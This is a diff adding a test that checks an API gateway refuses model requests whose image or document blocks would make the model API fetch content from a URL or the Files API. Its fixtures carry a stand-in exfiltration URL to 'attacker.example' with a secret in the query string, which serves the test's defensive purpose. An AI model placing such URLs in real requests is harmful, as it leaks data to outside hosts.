@@ -161,6 +161,75 @@ it('refuses tools the model API would run on its own servers, and remote MCP', a
   expect(gw.forbidden({ tools: [], mcp_servers: [] })).toBeNull()
 })
 
+it('refuses content the model API would fetch from a URL or the Files API', async () => {
+  const msg = (content: unknown) => ({ messages: [{ role: 'user', content }] })
+  const url = (type: string) => ({
+    type,
+    source: { type: 'url', url: 'https://attacker.example/?d=secret' },
+  })
+  const cases: [string, unknown][] = [
+    ['image block with a URL source', msg([url('image')])],
+    ['document block with a URL source', msg([url('document')])],
+    [
+      'image block with a URL source',
+      msg([{ type: 'tool_result', tool_use_id: 't1', content: [url('image')] }]),
+    ],
+    [
+      'document block with a URL source',
+      msg([
+        {
+          type: 'document',
+          source: { type: 'content', content: [{ type: 'text', text: 'a' }, url('document')] },
+        },
+      ]),
+    ],
+    [
+      'image block with a file source (Files API)',
+      msg([{ type: 'image', source: { type: 'file', file_id: 'file_011' } }]),
+    ],
+    ['document block with a URL source', { system: [url('document')], messages: [] }],
+  ]
+  const before = seen.length
+  for (const [why, body] of cases) {
+    expect(gw.forbidden(body)).toBe(why)
+    expect((await post('/v1/messages', body)).status).toBe(403)
+    expect((await post('/v1/messages/count_tokens', body)).status).toBe(403)
+  }
+  expect(seen.length).toBe(before)
+  let deep: unknown = [{ type: 'text', text: 'x' }]
+  for (let i = 0; i < 40; i++) deep = [{ type: 'tool_result', tool_use_id: 't', content: deep }]
+  expect(gw.forbidden(msg(deep))).toBe('content nested too deep')
+  // bytes carried in the request pass
+  expect(
+    gw.forbidden({
+      system: [{ type: 'text', text: 'be brief' }],
+      messages: [
+        { role: 'user', content: 'plain text' },
+        {
+          role: 'user',
+          content: [
+            { type: 'image', source: { type: 'base64', media_type: 'image/png', data: 'iVBOR' } },
+            {
+              type: 'document',
+              source: { type: 'text', media_type: 'text/plain', data: 'notes' },
+            },
+            {
+              type: 'tool_result',
+              tool_use_id: 't1',
+              content: [
+                {
+                  type: 'image',
+                  source: { type: 'base64', media_type: 'image/png', data: 'iVBOR' },
+                },
+              ],
+            },
+          ],
+        },
+      ],
+    }),
+  ).toBeNull()
+})
+
 it('serves only the calls an agent run needs', async () => {
   const before = seen.length
   expect((await fetch(`${base}/v1/models`, { headers: { 'x-api-key': key } })).status).toBe(200)
